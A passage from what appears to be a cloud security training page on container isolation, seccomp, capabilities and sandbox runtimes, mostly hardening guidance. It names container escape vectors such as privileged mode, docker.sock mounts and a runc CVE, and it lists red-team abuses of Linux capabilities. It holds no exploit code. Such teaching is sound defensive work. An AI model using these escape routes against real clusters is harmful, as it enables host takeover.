@@ -1,0 +1,1688 @@
+<section class="cs" id="pcsec2">
+<style>
+#pcsec2 .sbadge { background:rgba(45,212,191,.14); color:#5eead4; border:1px solid rgba(45,212,191,.3); }
+#pcsec2 .pc2-kpi-grid { display:grid; grid-template-columns:repeat(3,1fr); gap:10px; margin:14px 0; }
+#pcsec2 .pc2-kpi-card {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:11px 13px;
+  display:flex; flex-direction:column; gap:3px;
+}
+#pcsec2 .pc2-kpi-lbl {
+  font-family:'IBM Plex Mono',monospace; font-size:9.8px; color:var(--text3);
+  text-transform:uppercase; letter-spacing:.05em;
+}
+#pcsec2 .pc2-kpi-val { font-family:'IBM Plex Mono',monospace; font-size:20px; font-weight:700; color:var(--text); line-height:1.15; }
+#pcsec2 .pc2-kpi-sub { font-size:11px; color:var(--text3); line-height:1.35; }
+
+#pcsec2 .pc2-panel {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:14px 16px; margin-top:12px;
+}
+#pcsec2 .pc2-mini-lbl {
+  display:block; font-family:'IBM Plex Mono',monospace; font-size:9.8px; color:#94a3b8;
+  text-transform:uppercase; letter-spacing:.05em; margin-bottom:6px;
+}
+#pcsec2 .pc2-code-sm {
+  background:#09090d; border:1px solid var(--border); border-radius:8px; padding:11px 12px;
+  font-family:'IBM Plex Mono',monospace; font-size:11px; line-height:1.56; color:#cbd5e1;
+  white-space:pre-wrap; word-break:break-word; overflow-x:auto; margin:0;
+}
+#pcsec2 .pc2-canvas-wrap {
+  background:#090b10; border:1px solid var(--border); border-radius:10px; padding:12px;
+  display:flex; justify-content:center; align-items:center; margin:12px 0; overflow-x:auto;
+}
+#pcsec2 .pc2-canvas-wrap canvas { display:block; }
+
+#pcsec2 .pc2-ctrl-card {
+  display:flex; align-items:flex-start; gap:10px; padding:10px 12px; border-radius:9px;
+  background:var(--bg); border:1px solid var(--border2); cursor:pointer; transition:all .16s ease;
+  user-select:none;
+}
+#pcsec2 .pc2-ctrl-card:hover { border-color:rgba(45,212,191,.45); background:rgba(45,212,191,.04); }
+#pcsec2 .pc2-ctrl-card.on { border-color:rgba(74,222,128,.5); background:rgba(74,222,128,.08); }
+#pcsec2 .pc2-ctrl-card input { margin-top:3px; accent-color:#4ade80; width:15px; height:15px; cursor:pointer; flex-shrink:0; }
+#pcsec2 .pc2-ctrl-name { font-family:'IBM Plex Mono',monospace; font-size:11.2px; color:var(--text); font-weight:600; line-height:1.35; }
+#pcsec2 .pc2-ctrl-desc { font-size:11.2px; color:#94a3b8; margin-top:2px; line-height:1.42; }
+#pcsec2 .pc2-ctrl-pts { margin-left:auto; font-family:'IBM Plex Mono',monospace; font-size:10.5px; font-weight:700; color:#fca5a5; white-space:nowrap; }
+#pcsec2 .pc2-ctrl-card.on .pc2-ctrl-pts { color:#86efac; }
+
+#pcsec2 .pc2-score-box {
+  background:var(--bg); border:1px solid var(--border2); border-radius:10px; padding:14px 16px; margin-bottom:12px;
+}
+#pcsec2 .pc2-score-head { display:flex; align-items:center; justify-content:space-between; gap:12px; flex-wrap:wrap; margin-bottom:6px; }
+#pcsec2 .pc2-score-num { font-family:'IBM Plex Mono',monospace; font-size:28px; font-weight:700; line-height:1; }
+
+#pcsec2 .pc2-verdict {
+  padding:11px 14px; border-radius:9px; border:1px solid var(--border2); background:var(--bg2);
+  display:flex; align-items:flex-start; justify-content:space-between; gap:12px; flex-wrap:wrap; margin:10px 0;
+}
+#pcsec2 .pc2-verdict.allow { border-color:rgba(74,222,128,.45); background:rgba(74,222,128,.08); }
+#pcsec2 .pc2-verdict.drop { border-color:rgba(248,113,113,.45); background:rgba(248,113,113,.08); }
+#pcsec2 .pc2-verdict.warn { border-color:rgba(245,158,11,.42); background:rgba(245,158,11,.08); }
+
+#pcsec2 .pc2-chk-row { display:flex; flex-wrap:wrap; gap:8px; margin-bottom:10px; }
+#pcsec2 .pc2-chk-pill {
+  display:inline-flex; align-items:center; gap:7px; padding:6px 10px; border-radius:7px;
+  background:var(--bg); border:1px solid var(--border2); font-family:'IBM Plex Mono',monospace;
+  font-size:10.6px; color:var(--text2); cursor:pointer; user-select:none;
+}
+#pcsec2 .pc2-chk-pill input { accent-color:#2dd4bf; margin:0; cursor:pointer; }
+#pcsec2 .pc2-select {
+  background:#090b10; color:var(--text); border:1px solid var(--border2); border-radius:6px;
+  padding:7px 10px; font-family:'IBM Plex Mono',monospace; font-size:11.2px; width:100%; outline:none;
+}
+#pcsec2 .pc2-form-row { display:grid; grid-template-columns:1fr 1fr auto; gap:10px; align-items:end; margin-bottom:12px; }
+#pcsec2 .pc2-svg-ring { transition:opacity .2s ease, stroke-width .2s ease; }
+
+#pcsec2 .pc2-copy-btn {
+  font-family:'IBM Plex Mono',monospace; font-size:10px; padding:4px 10px; border-radius:6px;
+  border:1px solid var(--border2); background:var(--bg3); color:var(--text2); cursor:pointer;
+}
+#pcsec2 .pc2-copy-btn:hover { color:var(--text); border-color:rgba(96,165,250,.55); }
+
+#pcsec2 .pc2-alert-grid { display:grid; grid-template-columns:repeat(3,1fr); gap:8px; margin-bottom:12px; }
+#pcsec2 .pc2-alert-btn {
+  text-align:left; background:var(--bg); border:1px solid var(--border2); border-radius:8px;
+  padding:9px 11px; cursor:pointer; transition:all .15s ease; font-family:inherit; width:100%;
+}
+#pcsec2 .pc2-alert-btn:hover { border-color:rgba(248,113,113,.45); }
+#pcsec2 .pc2-alert-btn.active { border-color:rgba(248,113,113,.75); background:rgba(248,113,113,.09); }
+#pcsec2 .pc2-alert-name { font-size:11.8px; font-weight:600; color:var(--text); line-height:1.35; margin-top:4px; }
+
+@media (max-width:780px) {
+  #pcsec2 .pc2-kpi-grid, #pcsec2 .pc2-alert-grid { grid-template-columns:repeat(2,1fr); }
+  #pcsec2 .pc2-form-row { grid-template-columns:1fr; }
+}
+@media (max-width:520px) {
+  #pcsec2 .pc2-kpi-grid, #pcsec2 .pc2-alert-grid { grid-template-columns:1fr; }
+}
+</style>
+
+<div class="fase-intro" id="pcfi2">
+  <div class="fhero">
+    <div class="fhero-kicker">CS 02 · Cloud, DevSecOps & Purple Team · Phase 2 of 5</div>
+    <h2>Phase 2 — Container Internals, Image Supply Chain &amp; Kubernetes Security</h2>
+    <p>A container is not a tiny virtual machine — it is a regular Linux process fenced in by <strong>Namespaces, cgroups v2, Capabilities, Seccomp-BPF &amp; LSMs</strong> on top of a single shared kernel. This phase breaks down isolation mechanisms &amp; <em>container escapes</em>, building CVE-free <strong>Distroless</strong> images with <strong>Trivy 0.77.0</strong> and <strong>Cosign</strong> cryptographic signing, hardening <strong>Kubernetes RBAC / PSS Restricted / OPA &amp; Kyverno</strong> clusters, through to <strong>NetworkPolicy segmentation, mTLS Service Mesh &amp; Falco 0.45.2 (eBPF) runtime detection</strong>.</p>
+    <div class="smeta"><span class="mc">4 topics</span>
+        <span class="mc">Container &amp; Kubernetes</span>
+        <span class="mc">Seccomp · Distroless · Trivy 0.77.0 · Cosign · Kyverno · Falco 0.45.2 eBPF</span></div>
+  </div>
+  <div class="flist">
+    <button type="button" class="flist-item" onclick="goTo(5)">
+      <span class="flist-num">TOPIC 2.1 · INDEX 5</span>
+      <span class="flist-title">Container Internals, Isolation &amp; Runtime Escapes</span>
+      <span class="flist-desc">namespaces · cgroups v2 · seccomp · rootless</span>
+    </button>
+    <button type="button" class="flist-item" onclick="goTo(6)">
+      <span class="flist-num">TOPIC 2.2 · INDEX 6</span>
+      <span class="flist-title">Image Hardening, Distroless, Trivy 0.77.0 &amp; Container Signing (Cosign)</span>
+      <span class="flist-desc">multi-stage · sbom · sigstore keyless</span>
+    </button>
+    <button type="button" class="flist-item" onclick="goTo(7)">
+      <span class="flist-num">TOPIC 2.3 · INDEX 7</span>
+      <span class="flist-title">Kubernetes RBAC, Pod Security Standards (Restricted) &amp; OPA/Kyverno</span>
+      <span class="flist-desc">admission pipeline · least privilege · policy-as-code</span>
+    </button>
+    <button type="button" class="flist-item" onclick="goTo(8)">
+      <span class="flist-num">TOPIC 2.4 · INDEX 8</span>
+      <span class="flist-title">K8s NetworkPolicy, mTLS Service Mesh &amp; Falco 0.45.2 eBPF</span>
+      <span class="flist-desc">zero-trust pod traffic · cilium/istio · modern_ebpf</span>
+    </button>
+  </div>
+
+  <div class="topic-nav">
+    <div class="topic-nav-info">
+      <div class="topic-nav-counter">4 topics · Phase 2 of 5</div>
+      <div class="topic-nav-title">Start with: 2.1 Container Internals, Isolation &amp; Runtime Escapes</div>
+    </div>
+    <div class="topic-nav-btns">
+      <button class="tnbtn" onclick="goToPage('pcfi1')">← Phase 1</button>
+      <button class="tnbtn primary" onclick="goTo(5)">Start Phase 2 →</button>
+    </div>
+  </div>
+</div><!-- /pcfi2 -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.1 CONTAINER INTERNALS, ISOLATION & RUNTIME ESCAPES
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2a">
+  <div class="subtit"><span class="ac">2.1</span> Container Internals, Isolation &amp; Runtime Escapes <span class="subid">// namespaces · cgroups v2 · seccomp · rootless</span></div>
+
+  <div class="prose">
+    <p>One of the biggest misconceptions in cloud-native security is equating a <strong>container</strong> with a <strong>virtual machine (VM)</strong>. On a VM, each guest runs its own OS and kernel on top of a hypervisor. On Linux containers (Docker, containerd, CRI-O), every container on a node shares <strong>one and the exact same host Linux kernel</strong>. That is why a single misconfigured flag such as <code>--privileged</code> or a single kernel vulnerability such as <em>Dirty Pipe</em> or a <code>runc</code> file-descriptor bug (<code>CVE-2024-21626</code>) can break out of the container boundary (<strong>Container Escape</strong>) and immediately seize the underlying node along with every neighboring pod.</p>
+    <p>To isolate an ordinary Linux process as a container, the kernel chains together 6 layered defense mechanisms: <strong>Namespaces</strong> (restrict what a process can <em>see</em>), <strong>cgroups v2</strong> (restrict how much CPU/RAM/PIDs a process can <em>use</em> — preventing fork bombs and OOM DoS), <strong>Linux Capabilities</strong> (splitting monolithic <code>root</code> power into dozens of granular permissions), <strong>Seccomp-BPF</strong> (filtering which system calls may reach the kernel), <strong>LSMs such as AppArmor / SELinux MCS</strong> (mandatory access control on paths &amp; labels), and <strong>Rootless / User Namespace Remapping</strong> (mapping UID <code>0</code> inside the container to an unprivileged UID such as <code>100000</code> on the host).</p>
+  </div>
+
+  <!-- INTERACTIVE VIZ 1: Container Escape Vector & 5 Defense Rings SVG Explorer -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Container Escape &amp; Kernel Isolation Ring Explorer</div>
+    <div class="viz-body">
+      <div class="cs-ctrl-row" id="pc2_esc_btns">
+        <button type="button" class="cs-pill-btn active" data-esc="priv">--privileged</button>
+        <button type="button" class="cs-pill-btn" data-esc="sock">Mount docker.sock</button>
+        <button type="button" class="cs-pill-btn" data-esc="hostpid">hostPID + CAP_SYS_PTRACE</button>
+        <button type="button" class="cs-pill-btn" data-esc="cgroup">cgroup release_agent</button>
+        <button type="button" class="cs-pill-btn" data-esc="netraw">hostNetwork + NET_RAW</button>
+        <button type="button" class="cs-pill-btn" data-esc="runc">CVE-2024-21626 (runc)</button>
+      </div>
+
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 880 212" role="img" aria-label="Diagram of 5 container kernel isolation layers leading to the host node, highlighting rings breached during a container escape">
+          <defs>
+            <marker id="pc2_esc_arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#f87171"/>
+            </marker>
+          </defs>
+          <rect x="6" y="6" width="868" height="200" rx="12" fill="#0b0d13" stroke="rgba(255,255,255,0.09)"/>
+          <text x="24" y="29" font-family="IBM Plex Mono, monospace" font-size="11" font-weight="600" fill="#5eead4">RINGS OF CONTAINMENT: BYPASSED LAYERS -&gt; SHARED HOST KERNEL</text>
+
+          <rect x="20" y="54" width="102" height="106" rx="8" fill="#1e293b" stroke="#60a5fa" stroke-width="1.6"/>
+          <text x="71" y="96" font-family="DM Sans, sans-serif" font-size="10.8" font-weight="700" fill="#e0f2fe" text-anchor="middle">Compromised</text>
+          <text x="71" y="112" font-family="DM Sans, sans-serif" font-size="10.8" font-weight="700" fill="#fca5a5" text-anchor="middle">Container RCE</text>
+          <text x="71" y="132" font-family="IBM Plex Mono, monospace" font-size="8.4" fill="#94a3b8" text-anchor="middle">App Process</text>
+
+          <rect id="pc2_ring_0" class="pc2-svg-ring" x="142" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="190" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAYER 1</text>
+          <text x="190" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">User NS /</text>
+          <text x="190" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Non-Root</text>
+          <text id="pc2_rst_0" x="190" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_1" class="pc2-svg-ring" x="256" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="304" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAYER 2</text>
+          <text x="304" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Linux</text>
+          <text x="304" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Capabilities</text>
+          <text id="pc2_rst_1" x="304" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_2" class="pc2-svg-ring" x="370" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="418" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAYER 3</text>
+          <text x="418" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Seccomp-BPF</text>
+          <text x="418" y="121" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#cbd5e1" text-anchor="middle">~44+ syscalls</text>
+          <text id="pc2_rst_2" x="418" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_3" class="pc2-svg-ring" x="484" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="532" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAYER 4</text>
+          <text x="532" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">AppArmor /</text>
+          <text x="532" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">SELinux LSM</text>
+          <text id="pc2_rst_3" x="532" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect id="pc2_ring_4" class="pc2-svg-ring" x="598" y="54" width="96" height="106" rx="8" fill="#131622" stroke="#4ade80" stroke-width="2"/>
+          <text x="646" y="88" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#e2e8f0" text-anchor="middle">LAYER 5</text>
+          <text x="646" y="106" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">Namespaces &amp;</text>
+          <text x="646" y="121" font-family="DM Sans, sans-serif" font-size="10.4" font-weight="700" fill="#f8fafc" text-anchor="middle">cgroups v2</text>
+          <text id="pc2_rst_4" x="646" y="143" font-family="IBM Plex Mono, monospace" font-size="8.5" fill="#86efac" text-anchor="middle">HOLD</text>
+
+          <rect x="716" y="48" width="144" height="118" rx="9" fill="#451a1a" stroke="#f87171" stroke-width="2"/>
+          <text x="788" y="80" font-family="IBM Plex Mono, monospace" font-size="9" font-weight="700" fill="#fca5a5" text-anchor="middle">SHARED HOST</text>
+          <text x="788" y="100" font-family="DM Sans, sans-serif" font-size="11.5" font-weight="700" fill="#fee2e2" text-anchor="middle">Linux Kernel</text>
+          <text x="788" y="118" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fecaca" text-anchor="middle">/dev/sda · kubelet</text>
+          <text x="788" y="133" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fecaca" text-anchor="middle">K8s Node Secrets</text>
+
+          <line x1="122" y1="107" x2="140" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="238" y1="107" x2="254" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="352" y1="107" x2="368" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="466" y1="107" x2="482" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="580" y1="107" x2="596" y2="107" stroke="#f87171" stroke-width="1.6" marker-end="url(#pc2_esc_arr)"/>
+          <line x1="694" y1="107" x2="713" y2="107" stroke="#f87171" stroke-width="1.8" marker-end="url(#pc2_esc_arr)"/>
+          <text x="440" y="189" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#94a3b8" text-anchor="middle">Red = isolation layer bypassed/breached by escape vector · Green = still holding</text>
+        </svg>
+      </div>
+
+      <div class="pc2-panel">
+        <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;margin-bottom:8px;">
+          <div style="font-family:'IBM Plex Mono',monospace;font-size:12.5px;font-weight:700;color:var(--text);" id="pc2_esc_title"></div>
+          <span class="cs-badge-red" id="pc2_esc_sev">CRITICAL ESCAPE</span>
+        </div>
+        <div class="cs-split-2">
+          <div>
+            <span class="pc2-mini-lbl" style="color:#fca5a5;">Attack Mechanism &amp; Blast Radius</span>
+            <pre class="pc2-code-sm" id="pc2_esc_mech"></pre>
+          </div>
+          <div>
+            <span class="pc2-mini-lbl" style="color:#86efac;">Mandatory Hardening &amp; Mitigation</span>
+            <pre class="pc2-code-sm" id="pc2_esc_fix"></pre>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>The 8 Linux Namespaces, cgroups v2 &amp; Critical Capabilities</h4>
+    <p>Kubernetes and Docker isolate each process's view using <strong>8 Linux namespaces</strong> (including <code>time</code> since kernel 5.6). Enabling host flags such as <code>hostPID: true</code>, <code>hostNetwork: true</code>, or <code>hostIPC: true</code> immediately tears down those isolation fences. Alongside them, <strong>cgroups v2</strong> (single unified hierarchy under <code>/sys/fs/cgroup</code>) provides far more precise resource limits than cgroups v1 — including stopping <em>fork-bomb</em> attacks via <code>pids.max</code> and CPU/memory exhaustion.</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Kernel Primitive</th>
+        <th>What It Isolates</th>
+        <th>Risk When Misconfigured / Shared</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>pid</code> Namespace</td><td>Process ID tree (separate <code>PID 1</code> per container).</td><td><code>hostPID: true</code> exposes <code>/proc/&lt;host-pid&gt;/environ</code> &amp; enables ptrace injection.</td></tr>
+      <tr><td><code>net</code> Namespace</td><td>Interfaces, routing tables, ports, and iptables.</td><td><code>hostNetwork: true</code> can sniff host traffic &amp; reach node-local ports.</td></tr>
+      <tr><td><code>mnt</code> Namespace</td><td>Filesystem mount points &amp; root <code>pivot_root</code>.</td><td>Mounting <code>/</code> or <code>/var/run/docker.sock</code> = full host control.</td></tr>
+      <tr><td><code>user</code> Namespace</td><td>Container-to-host UID/GID mapping (<em>rootless</em>).</td><td>Without userNS, UID <code>0</code> inside the container = UID <code>0</code> in the host kernel!</td></tr>
+      <tr><td><code>ipc</code> / <code>uts</code> / <code>cgroup</code> / <code>time</code></td><td>Shared memory, hostname, cgroup hierarchy, clock.</td><td><code>hostIPC: true</code> exposes memory segments of host or neighboring pod processes.</td></tr>
+      <tr><td>Dangerous Capabilities</td><td><code>CAP_SYS_ADMIN</code>, <code>CAP_SYS_PTRACE</code>, <code>CAP_NET_RAW</code>, <code>CAP_DAC_OVERRIDE</code>.</td><td><code>SYS_ADMIN</code> is nearly equivalent to full root; <code>NET_RAW</code> allows ARP spoofing.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="prose">
+    <h4>Sandbox Runtime Comparison: <code>runc</code> vs gVisor vs Kata vs Firecracker</h4>
+    <p>For high-risk multi-tenant workloads (such as executing untrusted user code, public CI runners, or AI sandbox agents), relying on standard <code>runc</code> alone still leaves a shared kernel exposed. Use a <strong>sandboxed container runtime</strong> that breaks or shrinks the syscall surface exposed to the host kernel:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Runtime</th>
+        <th>Isolation Architecture</th>
+        <th>Overhead &amp; Compatibility</th>
+        <th>Best Use Case</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>runc</code> / <code>crun</code></td><td>Namespaces + cgroups v2 + Seccomp on shared host kernel.</td><td>Very low (~0%); high compatibility.</td><td>Trusted internal microservices that are already hardened.</td></tr>
+      <tr><td><strong>gVisor (<code>runsc</code>)</strong></td><td>User-space kernel (Sentry) intercepts syscalls before the host.</td><td>Low–medium (heavy I/O is slower).</td><td>GKE Sandbox, multi-tenant SaaS, third-party plugins/webhooks.</td></tr>
+      <tr><td><strong>Kata Containers</strong></td><td>Lightweight VM per pod (QEMU / Cloud Hypervisor) + separate kernel.</td><td>Medium (higher RAM per pod); requires nested virt.</td><td>High-regulation workloads (PCI/banking) &amp; untrusted code.</td></tr>
+      <tr><td><strong>AWS Firecracker</strong></td><td>Ultra-light Rust/KVM microVM (~5 ms boot).</td><td>Very small; foundation of Lambda &amp; Fargate.</td><td>FaaS, ephemeral CI runners, &amp; AI code-execution sandboxes.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / JSON</span><span class="cf">inspect-container-isolation.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Inspect namespaces, active capabilities, and seccomp state inside a lab container</span>
+<span class="fn">lsns</span> -p 1
+<span class="fn">grep</span> -E <span class="st">'^(CapEff|Seccomp|NoNewPrivs):'</span> /proc/self/status
+<span class="cm"># Hardened target: CapEff: 0000000000000000 · Seccomp: 2 (BPF filter active) · NoNewPrivs: 1</span>
+
+<span class="cm"># 2. Run Docker hardened + cgroups v2 limits (anti fork-bomb)</span>
+<span class="fn">docker</span> run --rm \
+  --user <span class="nm">10001:10001</span> \
+  --read-only --tmpfs /tmp:rw,noexec,nosuid,size=64m \
+  --cap-drop=ALL \
+  --security-opt no-new-privileges:true \
+  --security-opt seccomp=/etc/seccomp/runtime-default.json \
+  --pids-limit=<span class="nm">100</span> --memory=<span class="st">"256m"</span> --cpus=<span class="st">"0.5"</span> \
+  example-corp/webapp@sha256:0000exampledigest
+
+<span class="cm"># 3. Rootless mode (Docker / Podman): UID 0 in container maps to an unprivileged host UID!</span>
+<span class="fn">podman</span> info --format <span class="st">'{{.Host.Security.Rootless}}'</span>   <span class="cm"># true</span></pre></div>
+  </div>
+
+  <div class="callout info">
+    <div class="cico"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg></div>
+    <div class="ctxt">
+      <strong>Why <code>noexec,nosuid</code> on <code>/tmp</code> Is So Effective</strong>
+      When a container uses <code>readOnlyRootFilesystem: true</code>, attackers who compromise the app often download a dropper or miner into <code>/tmp</code> (since it remains writable). Mounting an <code>emptyDir</code> or <code>tmpfs</code> with <strong><code>noexec,nosuid,nodev</code></strong> prevents the kernel from executing any binary written to <code>/tmp</code>! (Note: some script interpreters can still read <code>/tmp/script.py</code>, so pair this with Falco runtime monitoring.)
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>6 Critical Linux Capabilities &amp; How Seccomp-BPF Filtering Works</h4>
+    <p>Dropping all capabilities (<code>--cap-drop=ALL</code>) and adding back only what is strictly required (for example <code>NET_BIND_SERVICE</code> if binding port &lt;1024 — though listening on port <code>8080</code> as non-root is better!) eliminates more than half of local escalation paths. Meanwhile, the <strong>Seccomp-BPF <code>RuntimeDefault</code></strong> profile in Docker/containerd blocks dozens of dangerous syscalls right at the Linux kernel entry gate.</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Capability</th><th>Legitimate Use</th><th>Red Team Abuse</th><th>Needed in Web App?</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><code>CAP_SYS_ADMIN</code></td><td>Mount FS, namespaces, eBPF, quotas.</td><td>Nearly full root; cgroup escape &amp; mounting host disks.</td><td><span class="cs-badge-red">NO</span></td></tr>
+      <tr><td><code>CAP_SYS_PTRACE</code></td><td>Process debugging (<code>strace</code> / <code>gdb</code>).</td><td>Read memory &amp; inject shellcode into other processes.</td><td><span class="cs-badge-red">NO</span></td></tr>
+      <tr><td><code>CAP_NET_RAW</code></td><td>ICMP <code>ping</code> &amp; raw packet sockets.</td><td>ARP spoofing, DNS poisoning, &amp; L2 segment sniffing.</td><td><span class="cs-badge-red">NO</span></td></tr>
+      <tr><td><code>CAP_NET_ADMIN</code></td><td>Manage routes, interfaces, &amp; firewall.</td><td>Disable iptables / hijack pod or host traffic.</td><td><span class="cs-badge-red">NO</span></td></tr>
+      <tr><td><code>CAP_DAC_OVERRIDE</code></td><td>Bypass file read/write permission checks.</td><td>Read/overwrite sensitive config files owned by other users.</td><td><span class="cs-badge-red">NO</span></td></tr>
+      <tr><td><code>CAP_CHOWN / SETUID</code></td><td>Change file owner / transition UID.</td><td>Create <code>setuid</code> binaries or take over system files.</td><td><span class="cs-badge-amber">RARE</span></td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">JSON</span><span class="cf">seccomp-deny-high-risk.json</span></div>
+    <div class="cbb"><pre>{
+  <span class="st">"defaultAction"</span>: <span class="st">"SCMP_ACT_ALLOW"</span>,
+  <span class="st">"comment"</span>: <span class="st">"Illustrative example; in production use RuntimeDefault (strict allowlist!)"</span>,
+  <span class="st">"syscalls"</span>: [
+    {
+      <span class="st">"names"</span>: [<span class="st">"kexec_load"</span>, <span class="st">"init_module"</span>, <span class="st">"finit_module"</span>, <span class="st">"bpf"</span>,
+                <span class="st">"mount"</span>, <span class="st">"umount2"</span>, <span class="st">"ptrace"</span>, <span class="st">"unshare"</span>, <span class="st">"reboot"</span>],
+      <span class="st">"action"</span>: <span class="st">"SCMP_ACT_ERRNO"</span>
+    }
+  ]
+}</pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Summary &amp; Lab — 2.1 Container Internals &amp; Runtime Escapes</h3>
+    <ul>
+      <li>Containers share <strong>1 Linux kernel</strong>; isolation depends on <strong>Namespaces</strong>, <strong>cgroups v2</strong>, <strong>Capabilities</strong>, <strong>Seccomp-BPF</strong>, <strong>AppArmor/SELinux</strong>, and <strong>User NS / Rootless</strong>.</li>
+      <li>Strictly avoid <code>--privileged</code>, mounting <code>/var/run/docker.sock</code>, and <code>hostPID/hostNetwork/hostIPC</code> flags in production.</li>
+      <li>For untrusted code execution (multi-tenant / AI agents), move from <code>runc</code> to <strong>gVisor</strong>, <strong>Kata Containers</strong>, or <strong>Firecracker</strong>.</li>
+      <li><strong>Self-Lab:</strong> Run <code>grep -E '^(CapEff|Seccomp|NoNewPrivs):' /proc/self/status</code> inside a default container vs a hardened container (<code>--cap-drop=ALL --security-opt no-new-privileges:true</code>) in your local lab, then compare the resulting hex <code>CapEff</code> values.</li>
+    </ul>
+  </div>
+</div><!-- /pc2a -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.2 IMAGE HARDENING, DISTROLESS, TRIVY 0.77.0 & CONTAINER SIGNING (COSIGN)
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2b">
+  <div class="subtit"><span class="ac">2.2</span> Image Hardening, Distroless, Trivy 0.77.0 &amp; Container Signing (Cosign) <span class="subid">// multi-stage · sbom · sigstore keyless</span></div>
+
+  <div class="prose">
+    <p>Almost every post-RCE exploit inside a container relies on built-in OS utilities that the production app never actually needs: <code>/bin/sh</code>, <code>bash</code>, <code>curl</code>, <code>wget</code>, <code>apt</code>, <code>apk</code>, or aging, CVE-laden <code>openssl</code>/<code>glibc</code> libraries. The most effective strategy is <strong>removing those tools from the runtime image</strong> via <strong>Multi-Stage Builds</strong> and minimal base images such as <strong>Distroless</strong> (Google), <strong>Chainguard / Wolfi</strong>, or <strong>Scratch</strong>.</p>
